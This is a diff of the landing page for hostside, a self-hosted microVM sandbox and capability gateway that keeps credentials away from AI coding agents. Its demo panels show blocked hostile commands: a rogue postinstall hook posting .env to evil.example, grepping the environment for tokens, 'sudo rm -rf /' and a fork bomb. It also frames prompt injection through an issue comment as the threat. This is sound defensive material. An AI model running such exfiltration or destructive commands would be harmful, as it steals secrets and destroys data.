+      <b class="lbl"><svg class="ico" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M8 1.5l5.5 2.2v4.1c0 3.3-2.3 5.7-5.5 6.7-3.2-1-5.5-3.4-5.5-6.7V3.7L8 1.5z"/><path d="M5.7 8.1l1.6 1.6 3.1-3.3"/></svg>The config <em>on the host</em></b>
+      <div class="term">
+        <div class="chrome" aria-hidden="true"><i></i><i></i><i></i></div>
+        <div class="cfg-bar"><span class="cfg-path">/etc/sb-cap/config.toml</span><span class="cfg-hint">click an entry</span></div>
+        <div class="cfg" role="group" aria-label="The gateway's config, with the entry for the command being shown">
+          <div class="blk on" data-t="git.push">
+            <button type="button" class="cfg-hdr" aria-expanded="true"><span class="cfg-chev" aria-hidden="true">&#9656;</span><span class="cfg-name t-sec">[capabilities."git.push"]</span><i class="cfg-sq full" aria-hidden="true" title="Tested on real GitHub"></i></button>
+            <div class="body"><div><div class="cfg-rows">
+              <div class="cfg-row"><span class="cfg-k">perm</span><span class="cfg-v cln">permissions = { contents = "write" }</span></div>
+              <div class="cfg-row"><span class="cfg-k">scope</span><span class="cfg-v cln">branch_prefix = "bot/"   # refs/heads/bot/ only</span></div>
+              <div class="cfg-row"><span class="cfg-k">limit</span><span class="cfg-v cln">ceiling = { per_minute = 10, per_day = 100 }</span></div>
+            </div></div></div>
+          </div>
+          <div class="blk" data-t="git.fetch">
+            <button type="button" class="cfg-hdr" aria-expanded="false"><span class="cfg-chev" aria-hidden="true">&#9656;</span><span class="cfg-name t-sec">[capabilities."git.fetch"]</span><i class="cfg-sq full" aria-hidden="true" title="Tested on real GitHub"></i></button>
+            <div class="body"><div><div class="cfg-rows">
+              <div class="cfg-row"><span class="cfg-k">perm</span><span class="cfg-v cln">permissions = { contents = "read" }</span></div>
+              <div class="cfg-row"><span class="cfg-k">scope</span><span class="cfg-v cln">upstream = "github"      # one repo per token</span></div>
+              <div class="cfg-row"><span class="cfg-k">limit</span><span class="cfg-v cln">ceiling = { per_minute = 20, per_day = 200 }</span></div>
+            </div></div></div>
+          </div>
+          <div class="blk" data-t="github.pr">
+            <button type="button" class="cfg-hdr" aria-expanded="false"><span class="cfg-chev" aria-hidden="true">&#9656;</span><span class="cfg-name t-sec">[capabilities."github.pr"]</span><i class="cfg-sq half" aria-hidden="true" title="Tested on stand-ins"></i></button>
+            <div class="body"><div><div class="cfg-rows">
+              <div class="cfg-row"><span class="cfg-k">route</span><span class="cfg-v cln">methods = ["POST"]</span></div>
+              <div class="cfg-row"><span class="cfg-k">path</span><span class="cfg-v cln">path_template = "/repos/{owner}/{repo}/pulls"</span></div>
+              <div class="cfg-row"><span class="cfg-k">scope</span><span class="cfg-v cln">github_pull_head_prefix = "bot/"</span></div>
+              <div class="cfg-row"><span class="cfg-k">limit</span><span class="cfg-v cln">ceiling = { per_minute = 5, per_day = 50 }</span></div>
+            </div></div></div>
+          </div>
+          <div class="blk" data-t="model.messages">
+            <button type="button" class="cfg-hdr" aria-expanded="false"><span class="cfg-chev" aria-hidden="true">&#9656;</span><span class="cfg-name t-sec">[capabilities."model.messages"]</span><i class="cfg-sq half" aria-hidden="true" title="Tested on stand-ins"></i></button>
+            <div class="body"><div><div class="cfg-rows">
+              <div class="cfg-row"><span class="cfg-k">route</span><span class="cfg-v cln">upstream = "model"</span></div>
+              <div class="cfg-row"><span class="cfg-k">path</span><span class="cfg-v cln">path_template = "/v1/messages"</span></div>
+              <div class="cfg-row"><span class="cfg-k">limit</span><span class="cfg-v cln">ceiling = { per_minute = 30, per_day = 2000 }</span></div>
+            </div></div></div>
+          </div>
+          <div class="blk" data-t="tools.mcp">
+            <button type="button" class="cfg-hdr" aria-expanded="false"><span class="cfg-chev" aria-hidden="true">&#9656;</span><span class="cfg-name t-sec">[capabilities."tools.mcp"]</span><i class="cfg-sq none" aria-hidden="true" title="Planned"></i></button>
+            <div class="body"><div><div class="cfg-rows">
+              <div class="cfg-row"><span class="cfg-k">route</span><span class="cfg-v cln">kind = "http_route"</span></div>
+              <div class="cfg-row"><span class="cfg-k">path</span><span class="cfg-v cln">path_template = "/mcp"</span></div>
+              <div class="cfg-row"><span class="cfg-k">limit</span><span class="cfg-v cln">ceiling = { per_minute = 60, per_day = 2000 }</span></div>
+              <div class="cfg-row"><span class="cfg-k">note</span><span class="cfg-v cln"># proposal 0009; not in the tree yet</span></div>
+            </div></div></div>
+          </div>
+          <div class="blk" data-t="notes.read">
+            <button type="button" class="cfg-hdr" aria-expanded="false"><span class="cfg-chev" aria-hidden="true">&#9656;</span><span class="cfg-name t-sec">[capabilities."notes.read"]</span><i class="cfg-sq half" aria-hidden="true" title="Tested on stand-ins"></i></button>
+            <div class="body"><div><div class="cfg-rows">
+              <div class="cfg-row"><span class="cfg-k">route</span><span class="cfg-v cln">upstream = "notes"</span></div>
+              <div class="cfg-row"><span class="cfg-k">scope</span><span class="cfg-v cln">allow_prefixes = ["/notes"]  # never /notes-private</span></div>
+              <div class="cfg-row"><span class="cfg-k">limit</span><span class="cfg-v cln">ceiling = { per_minute = 60, per_day = 2000, concurrent = 4 }</span></div>
+            </div></div></div>
+          </div>
         </div>
-      </div><span>Each is a named operation with its own checks and ceilings.</span></div>
-      <div class="txt sidev">
-        <h2>It can <b>ask</b>.</h2>
-        <p><code>git push origin HEAD:bot/fix-123</code>. The gateway checks <b>repo, branch and quota</b>, then makes the call <b>itself</b>. The key stays put.</p>
+      </div>
+      <p class="cfg-leg"><span><i class="cfg-sq full" aria-hidden="true"></i>Real GitHub</span><span><i class="cfg-sq half" aria-hidden="true"></i>Stand-in</span><span><i class="cfg-sq none" aria-hidden="true"></i>Planned</span></p>
+      </div>
+      <div class="ask-r">
+        <div class="txt sidev">
+          <h2>It can <b>ask</b>.</h2>
+          <p>The sandbox asks by name. The gateway checks <b>repo, branch and quota</b>, then makes the call <b>itself</b>. The key stays put.</p>
+        </div>
+        <div class="eg">
+        <b class="lbl vm-lbl"><svg class="ico" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M8 1.8l5.5 3.1v6.2L8 14.2 2.5 11.1V4.9L8 1.8z"/><path d="M2.5 4.9L8 8l5.5-3.1M8 8v6.2"/></svg>In the sandbox <em>inside the microVM</em></b>
+        <div class="term vm flip">
+          <div class="chrome" aria-hidden="true"><i></i><i></i><i></i></div>
+          <div class="exs">
+            <div class="ex on" data-t="git.push" data-ico="git" data-tone="git">
+              <div class="line">git push origin HEAD:bot/fix-123</div>
+            </div>
+            <div class="ex" data-t="git.fetch" data-ico="git" data-tone="git">
+              <div class="line">git clone cap::github/example-org/example-repo</div>
+            </div>
+            <div class="ex" data-t="github.pr" data-ico="git" data-tone="git">
+              <div class="line">curl --unix-socket "$SB_CAP_SOCK" http://cap/call/github.pr/repos/o/r/pulls \</div>
+              <div class="line cont">  -d '{"title":"Fix 123","head":"bot/fix-123","base":"main"}'</div>
+            </div>
+            <div class="ex" data-t="model.messages" data-ico="spark" data-tone="ai">
+              <div class="line">ANTHROPIC_BASE_URL=http://127.0.0.1:8787/call/model.messages claude</div>
+            </div>
+            <div class="ex" data-t="tools.mcp" data-ico="plug" data-tone="ai">
+              <div class="line">claude mcp add --transport http tools \</div>
+              <div class="line cont">  http://127.0.0.1:18787/call/tools.mcp/mcp</div>
+            </div>
+            <div class="ex" data-t="notes.read" data-ico="file" data-tone="local">
+              <div class="line">curl --unix-socket "$SB_CAP_SOCK" http://cap/call/notes.read/notes/today</div>
+            </div>
+          </div>
+        </div>
+        <div class="caps">
+          <p class="cap on" data-t="git.push">Checks every ref starts with <code>bot/</code>, then mints a short-lived token for this repo alone.</p>
+          <p class="cap" data-t="git.fetch">Clones through the gateway with a read-only token scoped to one repository.</p>
+          <p class="cap" data-t="github.pr">Checks the route, JSON body keys and <code>bot/</code> head branch before calling GitHub. No merge.</p>
+          <p class="cap" data-t="model.messages">The host attaches the real API key and streams the answer back. The VM holds a dummy.</p>
+          <p class="cap" data-t="tools.mcp">Routes MCP tool calls through the gateway with per-minute and per-day ceilings.</p>
+          <p class="cap" data-t="notes.read">Forwards read-only calls to a local host tool on a Unix socket, restricted to <code>/notes</code>.</p>
+        </div>
+        </div>
       </div>
       <i class="lane"><em class="b">vsock 1081</em></i>
     </section>
@@ -418,16 +917,102 @@
     <section class="beat pair no">
       <div class="txt hostv">
         <h2>What you didn't grant <b>stops on the host</b>.</h2>
-        <p>The gateway refuses it <b>before any token exists</b>. Nothing leaves.</p>
+        <p>Prompt injection, a rogue dependency, a bad patch: the gateway refuses it <b>before any token exists</b>, and the proxy drops unlisted hosts. Nothing leaves.</p>
       </div>
-      <div class="eg"><span class="mono">$ git push origin HEAD:main</span><span class="mono" style="color: var(--no); font-weight: 700">403 scope</span></div>
+      <div class="eg">
+      <b class="lbl vm-lbl"><svg class="ico" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M8 1.8l5.5 3.1v6.2L8 14.2 2.5 11.1V4.9L8 1.8z"/><path d="M2.5 4.9L8 8l5.5-3.1M8 8v6.2"/></svg>In the sandbox <em>inside the microVM</em></b>
+      <div class="term vm flip"><div class="chrome" aria-hidden="true"><i></i><i></i><i></i></div>
+        <div class="exs">
+          <div class="ex on" data-t="push main" data-ico="git" data-tone="lock">
+            <div class="line">git push origin HEAD:main</div>
+            <div class="out bad">403 scope <span class="dim">· ref must start with bot/</span></div>
+          </div>
+          <div class="ex" data-t="postinstall" data-ico="pkg" data-tone="lock">
+            <div class="line">npm ci   # rogue postinstall hook runs in the VM</div>
+            <div class="out"><span class="dim">postinstall: env | grep -i token →</span> <span class="bad">(empty)</span></div>
+            <div class="out"><span class="dim">postinstall: curl https://evil.example -d @.env →</span> <span class="bad">403 Forbidden</span></div>
+          </div>
+          <div class="ex" data-t="wrong repo" data-ico="lock" data-tone="lock">
+            <div class="line">git clone cap::github/acme/payroll</div>
+            <div class="out bad">403 scope <span class="dim">· repo not in grant</span></div>
+          </div>
+          <div class="ex" data-t="steal env" data-ico="term" data-tone="lock">
+            <div class="line">env | grep -iE 'token|key|secret'</div>
+            <div class="out bad">(empty) <span class="dim">· exit 1</span></div>
+          </div>
+        </div>
+      </div>
+      <div class="caps">
+        <p class="cap on" data-t="push main">Checked ref by ref on the host before any GitHub token is minted.</p>
+        <p class="cap" data-t="postinstall">Even during <code>deps-npm</code>, a package's install script finds no credentials and can't reach any host outside the list.</p>
+        <p class="cap" data-t="wrong repo">Tokens are minted for one granted repository at a time, never the whole org.</p>
+        <p class="cap" data-t="steal env">No credential lives inside the microVM unless you explicitly put one there.</p>
+      </div>
+      </div>
       <i class="lane"></i>
     </section>
   </div>
 </div>
 
-<section class="sec" aria-labelledby="h-lanes">
-  <h2 id="h-lanes">Three ways through the wall</h2>
+<div class="plain">
+<section class="sec" id="what" aria-labelledby="h-what">
+<div class="shard l" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+<div class="sheet what">
+  <h2 id="h-what">What it is</h2>
+  <p>Five small Rust programs on one Linux box with KVM, and a sixth in every guest. The broker is the only one your tooling talks to; the runner is the only one that touches a virtual machine; the gateway is the only one that holds a key.</p>
+  <figure class="yourbox" aria-labelledby="hb-title">
+    <div class="hb">
+      <p class="hb-title" id="hb-title">Your box: one Linux host with KVM</p>
+      <div class="hb-grid">
+        <div class="hb-you">
+          <div class="term"><div class="chrome" aria-hidden="true"><i></i><i></i><i></i></div>
+            <div class="exs one"><div class="line">hostside run sw-dev-1 -- cargo test</div></div>
+          </div>
+          <p class="hb-cap">Your tooling: the <code>hostside</code> CLI, curl, anything that speaks HTTP over a socket.</p>
+        </div>
+        <i class="hb-wire w1" aria-hidden="true"><span>a Unix socket per agent</span></i>
+        <div class="hb-progs">
+          <div class="bin up" tabindex="0"><b>sandbox-broker</b><span>the API and the records</span>
+            <div class="tip" role="tooltip">The <code>/v1</code> API your tooling calls. Caps, the usage ledger and the private audit, in SQLite; the sweep of orphaned and expired sandboxes. It dials nothing on the network. <a href="https://github.com/storkme/hostside/tree/main/crates/broker">The code</a></div>
+          </div>
+          <i class="hb-hwire" aria-hidden="true"></i>
+          <div class="bin up" tabindex="0"><b>sb-runner</b><span>boots and jails each guest</span>
+            <div class="tip" role="tooltip">Starts and ends Firecracker guests through the jailer: their disks and deadlines, on a Unix socket API. The one program that runs as root. <a href="https://github.com/storkme/hostside/tree/main/crates/runner">The code</a></div>
+          </div>
+          <i class="hb-vwire" aria-hidden="true"><span>the grants</span></i>
+          <span class="hb-gap" aria-hidden="true"></span>
+          <i class="hb-vwire" aria-hidden="true"><span>one per guest</span></i>
+          <div class="bin" tabindex="0"><b>sb-cap</b><span>the menu, the grants, the keys</span>
+            <div class="tip" role="tooltip">The capability gateway. Judges each call against a menu and a grant, then carries it out with a key that never enters a guest. <a href="https://github.com/storkme/hostside/tree/main/crates/cap-gateway">The code</a></div>
+          </div>
+          <span class="hb-gap" aria-hidden="true"></span>
+          <div class="bin" tabindex="0"><b>sb-proxy</b><span>a guest's hostname list</span>
+            <div class="tip" role="tooltip">A checking proxy, one process per guest: the guest's only way to the network, and only to the hostnames on its list. The proxy reads the name, never the TLS. <a href="https://github.com/storkme/hostside/tree/main/crates/proxy">The code</a></div>
+          </div>
+        </div>
+        <i class="hb-wire w2" aria-hidden="true"><span>boots and jails</span></i>
+        <i class="hb-wire w3 back" aria-hidden="true"><span>vsock 1080 · 1081</span></i>
+        <div class="hb-vms">
+          <div class="hb-vm" tabindex="0"><b>sw-dev-1</b><span><code>sb-agent</code> · the code · a disk · no NIC</span>
+            <div class="tip" role="tooltip"><code>sb-agent</code> is PID 1 of every guest: the protocol over vsock, detached commands, the loopback bridge. Everything else in here is whatever the agent was told to run. <a href="https://github.com/storkme/hostside/tree/main/crates/agent">The code</a></div>
+          </div>
+          <div class="hb-vm" tabindex="0"><b>sw-dev-2</b><span><code>sb-agent</code> · the code · a disk · no NIC</span>
+            <div class="tip" role="tooltip">One microVM per task. It can be root, install packages and run servers, and it reaches nothing of yours.</div>
+          </div>
+          <div class="hb-vm off"><b>stopped</b><span>its disk kept, or thrown away</span></div>
+        </div>
+      </div>
+      <p class="hb-out"><b>↳ from the gateway, with a key that never leaves the box:</b> GitHub · a model API · tools of yours</p>
+    </div>
+    <p class="hb-detail" aria-live="polite">Hover or tap a program or a guest, and its explanation appears here.</p>
+  </figure>
+  <p>The broker speaks to its runners alone, each over a Unix socket, and to a guest's agent through the runner. A guest has no network card; its only links to the host are virtual sockets, answered by the runner, the proxy and the gateway. Those are the three ways out, drawn next.</p>
+</div>
+</section>
+<section class="sec" id="lanes" aria-labelledby="h-lanes">
+<div class="shard r" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+<div class="sheet">
+    <h2 id="h-lanes">Three ways through the wall</h2>
   <p>Each is a process on the host that checks, limits and records. Switch the hostname list, pick a tool, pull the killswitch.</p>
       <div class="lz-wrap">
       <div class="lz" id="lz">
@@ -435,7 +1020,7 @@
 
         <div class="c h r2 drive"><div class="card">
           <h3>Control API</h3>
-          <ul><li>POST /v1/sandboxes</li><li>POST …/commands <span>cargo test</span></li><li>PUT …/files <span>tar.gz in</span></li><li>PUT …/profile <span>deny-all</span></li></ul>
+          <ul><li>POST /v1/sandboxes</li><li>POST …/commands <span>cargo test</span></li><li>PUT …/files <span>tar.gz in</span></li><li>POST …/stream <span>bytes both ways</span></li><li>PUT …/profile <span>deny-all</span></li></ul>
           <p>HTTP on a Unix socket: curl, CI, your runner. The caller's uid is its identity. No token, no TCP.</p>
         </div></div>
         <div class="w gap r2"></div>
@@ -496,25 +1081,13 @@
         <div class="c v r5"><div class="node"><span class="t">GET /_grants</span><span id="lz-grants" aria-live="polite">holds: git.push, github.pr, model.messages, tools.mcp</span></div></div>
       </div>
       </div>
+</div>
 </section>
 
-<section class="sec" id="why" aria-labelledby="h-why">
-  <h2 id="h-why">Hiding the key is half of it</h2>
-  <p>A proxy that swaps a placeholder for the real token keeps the key safe. The code still has the token's full reach while it runs. hostside moves the decision as well as the key: the sandbox asks for one operation, and the host checks which one.</p>
-  <div class="tbl" tabindex="0" role="region" aria-label="Comparison of three designs"><table class="matrix">
-    <thead><tr><th></th><th class="lite">Token in the sandbox</th><th class="lite">Token swapped in by a proxy</th><th class="us">hostside</th></tr></thead>
-    <tbody>
-      <tr><th scope="row">Where the key is</th><td>In the sandbox</td><td>On the host, in the proxy</td><td class="us">On the host, in the gateway</td></tr>
-      <tr><th scope="row">What hostile code can take</th><td>The key</td><td>Nothing</td><td class="us">Nothing</td></tr>
-      <tr><th scope="row">What it can do while it runs</th><td>Anything the key can</td><td>Anything the key can</td><td class="us">What you named: this repository, this branch prefix, this route, this many calls</td></tr>
-      <tr><th scope="row">What the sandbox must trust</th><td>Nothing extra</td><td>The proxy's root CA</td><td class="us">Nothing extra. TLS stays end to end</td></tr>
-      <tr><th scope="row">Unmodified <code>gh</code> and SDKs</th><td>Work</td><td>Work</td><td class="us lost">Don't. Git goes through a <code>cap::</code> remote. Other clients need a base URL you can point at the gateway</td></tr>
-      <tr><th scope="row">Data leaving by an allowed host or a free-text field</th><td>Possible</td><td>Possible</td><td class="us lost">Possible</td></tr>
-    </tbody>
-  </table></div>
-</section>
 
 <section class="sec" id="meets" aria-labelledby="h-meets">
+<div class="shard l" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+<div class="sheet">
   <h2 id="h-meets">What hostile code meets</h2>
   <p>Say an issue comment talks the model into trying something else. Each attempt is made in the sandbox. Each answer comes from the host.</p>
   <div class="tbl" tabindex="0" role="region" aria-label="What hostile code meets"><table class="meets">
@@ -529,47 +1102,45 @@
       <tr><td><code>sudo rm -rf /</code>, a fork bomb, a full disk</td><td><b>It breaks its own VM.</b> CPU, memory, disk and lifetime are bounded from outside.</td></tr>
     </tbody>
   </table></div>
-  <p><b>What this doesn't close.</b> Command output still reaches your tooling and your model. Any allowed hostname or free-text field can carry data out. A pushed branch runs whatever CI you attach to it. The full list is under <a href="./security.html#gaps">known gaps</a>.</p>
+  <p><b>What this doesn't close.</b> Command output still reaches your tooling and your model. Any allowed hostname or free-text field can carry data out. A pushed branch runs whatever CI you attach to it. The full list is under <a href="./docs/security.html#known-gaps">known gaps</a>.</p>
+</div>
 </section>
 
 <section class="sec" id="run" aria-labelledby="h-run">
-  <h2 id="h-run">Run the proof</h2>
-  <p>Real Firecracker, the jailer, the proxy and the gateway in one container, with a stand-in code host in GitHub's place. It runs the smoke test across its phases.</p>
+<div class="shard r" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+<div class="sheet">
+    <h2 id="h-run">Try it, or install it</h2>
+  <p>Run the full stack in one container with a stand-in code host, or install it onto a systemd Linux host with the installer script.</p>
   <dl class="facts">
-    <div><dt>Host</dt><dd>Linux on x86-64 with <code>/dev/kvm</code>, <code>/dev/vhost-vsock</code> and cgroups v2.</dd></div>
+    <div><dt>Host</dt><dd>Linux on x86-64 with <code>/dev/kvm</code> and cgroups v2.</dd></div>
     <div><dt>To build</dt><dd>Docker, and stable Rust with the <code>x86_64-unknown-linux-musl</code> target.</dd></div>
     <div><dt>It downloads</dt><dd>Firecracker v1.18.0 and its CI kernel 6.18.62, each checked against a pinned sum.</dd></div>
   </dl>
+  <p>The binaries still carry the project's working name: <code>sandbox-broker</code>, and <code>sb-*</code> for the rest.</p>
   <div class="cols">
     <div>
-      <h3>Build it and prove it</h3>
+      <h3>Prove it in one container</h3>
 <pre tabindex="0">image/fetch-kernel.sh   <i># kernel, Firecracker</i>
 image/build.sh          <i># the guest image</i>
 cargo build --release --locked
 scripts/kvm_proof.sh</pre>
-      <p>A pass prints <code>Summary: N/N checks passed</code>, about a minute once everything is built. No credential outlives the run.</p>
+      <p>Prints <code>Summary: N/N checks passed</code> in about a minute once built. No credential outlives the run.</p>
     </div>
     <div>
-      <h3>Keep the stack up</h3>
-<pre tabindex="0">SB_HOLD=1 SB_HOLD_DIR=/path/to/a/directory/of/yours \
-  scripts/kvm_proof.sh</pre>
-      <p>The same stack, with one client, <code>dev</code>, on <code>$SB_HOLD_DIR/dev/api.sock</code>. Your uid is its caller.</p>
-    </div>
-    <div>
-      <h3>Then drive one, from another shell</h3>
-<pre tabindex="0">SB_HOLD_DIR=/path/to/a/directory/of/yours
-c() { curl -s --unix-socket "$SB_HOLD_DIR/dev/api.sock" "$@"; echo; }
-c -X POST http://broker/v1/sandboxes \
-  -d '{"task":"smoke","persistent":true}'
-c -X POST http://broker/v1/sandboxes/sw-dev-1/commands \
-  -d '{"command":"echo","args":["hi"]}'
-c -X POST http://broker/v1/sandboxes/sw-dev-1/stop</pre>
-      <p>The README has the full flow and a config for the broker alone.</p>
+      <h3>Install on a Linux host</h3>
+<pre tabindex="0">sudo scripts/install.sh              <i># install</i>
+sudo scripts/install.sh --check      <i># verify configs</i>
+sudo scripts/install.sh --uninstall  <i># remove (--purge)</i></pre>
+      <p>Installs users, binaries, Firecracker, and systemd units without overwriting your configs or starting services. Pass <code>--dry-run</code> to preview every step.</p>
     </div>
   </div>
+  <p>Want a held container stack to drive with <code>hostside</code> (<code>SB_HOLD=1 scripts/kvm_proof.sh</code>) or full config examples? See <a href="./docs/run-it.html">Run it</a> and the <a href="./docs/quickstart.html">Quickstart</a>.</p>
+</div>
 </section>
 
 <section class="sec" id="fit" aria-labelledby="h-fit">
+<div class="shard l" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+<div class="sheet">
   <h2 id="h-fit">When it fits, and when it doesn't</h2>
   <div class="cols fit">
     <div class="yes">
@@ -591,26 +1162,68 @@ c -X POST http://broker/v1/sandboxes/sw-dev-1/stop</pre>
       </ul>
     </div>
   </div>
+</div>
 </section>
 
+<section class="sec" id="compare" aria-labelledby="h-compare">
+<div class="shard r" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+<div class="sheet">
+  <h2 id="h-compare">A container, a hosted sandbox, or this</h2>
+  <p>The two things most people reach for. Each is the right tool for part of what hostside does. This compares them as they come: out of the box, neither keeps a credential out of the sandbox while the code still gets to use it, and neither checks the operation itself.</p>
+  <div class="tbl" tabindex="0" role="region" aria-label="Comparison with a Docker container and a hosted sandbox"><table class="matrix">
+    <thead><tr><th></th><th class="lite">A Docker container per task</th><th class="lite">A hosted sandbox, <a href="https://e2b.dev/docs/sandbox/internet-access">like E2B</a></th><th class="us">hostside</th></tr></thead>
+    <tbody>
+      <tr><th scope="row">What the code runs in</th><td data-label="Docker container">A container, on your host's kernel</td><td data-label="Hosted sandbox">A microVM, on the provider's machines</td><td class="us" data-label="hostside">A microVM, on your machine</td></tr>
+      <tr><th scope="row">Where the work runs</th><td data-label="Docker container">Your machine</td><td data-label="Hosted sandbox">Theirs</td><td class="us" data-label="hostside">Your machine</td></tr>
+      <tr><th scope="row">A kernel exploit inside</th><td data-label="Docker container">Reaches the host's kernel</td><td data-label="Hosted sandbox">Stops at the guest kernel</td><td class="us" data-label="hostside">Stops at the guest kernel</td></tr>
+      <tr><th scope="row">Network</th><td data-label="Docker container">Whatever <code>docker run</code> allows. Open by default</td><td data-label="Hosted sandbox">Outbound internet by default; an off switch and allow lists</td><td class="us" data-label="hostside">No network card. Named hostnames only, and back to none after about 15 min</td></tr>
+      <tr><th scope="row">A credential the code needs</th><td data-label="Docker container">Passed in as an env var or a file. The code holds it</td><td data-label="Hosted sandbox">Passed in as an env var. The code holds it, unless you put a gateway in front</td><td class="us" data-label="hostside">None inside. The host holds it and makes the call the sandbox asks for</td></tr>
+      <tr><th scope="row">To start</th><td data-label="Docker container"><code>docker run</code></td><td data-label="Hosted sandbox">An SDK and an account</td><td class="us" data-label="hostside">Three binaries, a config for each, and a socket per client</td></tr>
+    </tbody>
+  </table></div>
+  <p><b>Both can be hardened.</b> A container with <code>--network none</code>, a read-only root and a profile that drops what root can do is a long way from <code>docker run</code>, and a runtime with its own kernel, such as Kata or gVisor, moves the kernel line too. A hosted sandbox can switch its internet off, and a gateway in front of a model API keeps that one key off the sandbox. What neither gives you is the operation being decided on the host: a push to one branch prefix of one repository, a pull request that cannot merge, each checked before any token exists. A hosted sandbox is also the right choice when you would rather not run a machine. hostside assumes you do.</p>
+  <p class="src">Defaults as documented in December 2026: <a href="https://e2b.dev/docs/sandbox/internet-access">E2B on internet access</a>, and <code>docker run</code>'s own.</p>
+</div>
+</section>
 <section class="sec" id="proven" aria-labelledby="h-proven">
+<div class="shard l" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+<div class="sheet">
   <h2 id="h-proven">What's proven, what isn't</h2>
-  <p>Alpha. Self-hosted, Linux only. Read the <a href="./security.html#gaps">known gaps</a> before you rely on it.</p>
+  <p>Alpha. Self-hosted, Linux only. Read the <a href="./docs/security.html#known-gaps">known gaps</a> before you rely on it. As of 7 December 2026:</p>
   <ul class="ledger">
-    <li class="full"><b>git fetch and push through the gateway</b><span>52 of 52 checks against real GitHub, on a scratch repository.</span></li>
-    <li class="half"><b>Pull requests, model calls, MCP tools</b><span>Against stand-ins only.</span></li>
-    <li class="half"><b>Claude Code in a VM with no network</b><span>One turn and one MCP tool call, by hand, against stand-ins.</span></li>
+    <li class="full"><b>Coding agents in sandboxes</b><span>29 runs of Claude Code (Sonnet and Haiku) in guests with no network, through the gateway to the real model API: cloning, building, running test suites of up to 2,350 tests, pushing. No sandbox operation failed.</span></li>
+    <li class="full"><b>Open-source projects</b><div class="d"><p>Cloned through the gateway and built in sandboxes by those agents:</p>
+      <ul class="proj">
+        <li><b>uv</b><i>Rust</i>A cold build from source in 4 min 18 s. Its newest release wanted a newer Rust than the image had (updated since), and its release build ran out of a 4 GB sandbox.</li>
+        <li><b>Vite</b><i>TypeScript</i>Installed and built, and 1,331 unit tests passed.</li>
+        <li><b>sharp, esbuild</b><i>npm</i>Installed with their native parts, from the registry alone.</li>
+        <li><b>Playwright, Prisma</b><i>npm</i>Their browser and engine downloads were refused: those hosts are on no profile until an operator adds them.</li>
+        <li><b>psycopg2</b><i>Python</i>Stopped on PostgreSQL headers the image lacked; added since.</li>
+        <li>A test suite written to misbehave: everything it did stayed in its own VM.</li>
+      </ul></div></li>
+    <li class="full"><b>git fetch, push and pull requests</b><span>52 of 52 checks against real GitHub by hand, then 25 draft pull requests opened by those agents.</span></li>
+    <li class="full"><b>MCP tools</b><span>Atlassian's Jira MCP service through the gateway: 55 of 55 checks, then tickets read and commented on in the agents' runs.</span></li>
+    <li class="full"><b>Installing on a fresh host</b><span>A clean Ubuntu 24.04 VM, by the install page: install, a sandbox, an upgrade, uninstall and purge.</span></li>
+    <li class="half"><b>Attacked by AI agents</b><span>86 minutes against a stack with stand-in services: no boundary crossed, three low findings.</span></li>
     <li class="none"><b>Honeytokens</b><span>Planned: a decoy credential that trips the killswitch by itself. Not in the tree.</span></li>
     <li class="none"><b>Outside security review</b><span>None yet. Not audited.</span></li>
   </ul>
   <p class="key">Filled: checked against the real thing. Half: against a stand-in. Hollow: not yet.</p>
+  <div class="fb-row">
+    <a class="btn ghost" href="https://github.com/storkme/hostside/issues/new/choose">Send feedback</a>
+    <span>Rough edges, bug reports, and docs notes are welcome on GitHub.</span>
+  </div>
+</div>
 </section>
+</div>
 
 </main>
+<div class="end">
 <footer class="foot">
   <span class="wm"><b>host</b><i>side</i></span>
-  <a href="./channels.html">Ways out</a><a href="./capabilities.html">Capabilities</a><a href="./security.html">Security</a><span>Apache-2.0 or MIT</span>
+  <a href="./docs/quickstart.html">Get started</a><a href="./docs/channels.html">Ways out</a><a href="./docs/capabilities.html">Capabilities</a><a href="./docs/security.html">Security</a><a href="https://github.com/storkme/hostside/issues/new/choose">Feedback</a><a href="https://github.com/storkme/hostside">GitHub</a><a href="mailto:info@hostside.dev">info@hostside.dev</a><span><a href="https://github.com/storkme/hostside/blob/main/LICENSE-APACHE">Apache-2.0</a> or <a href="https://github.com/storkme/hostside/blob/main/LICENSE-MIT">MIT</a></span>
 </footer>
+</div>
 </div>
 
 <script>
@@ -618,92 +1231,303 @@ c -X POST http://broker/v1/sandboxes/sw-dev-1/stop</pre>
   var $ = function (s, r) { return (r || document).querySelector(s); };
   var $$ = function (s, r) { return [].slice.call((r || document).querySelectorAll(s)); };
   var calm = matchMedia('(prefers-reduced-motion: reduce)').matches;
+  function swap(el, set) { set(); el.classList.remove('swap'); void el.offsetWidth; el.classList.add('swap'); }
   function press(group, btn) { $$('button', group).forEach(function (b) { b.setAttribute('aria-pressed', b === btn ? 'true' : 'false'); }); }
   document.documentElement.classList.add('js');
 
-  // the background figure: #bg=bands|rules|grid|bricks|contours|shards|none picks one to compare
-  function fromHash() {
-    var root = document.documentElement, b = (location.hash.match(/bg=(\w+)/) || [])[1];
-    if (b) root.dataset.bg = b;
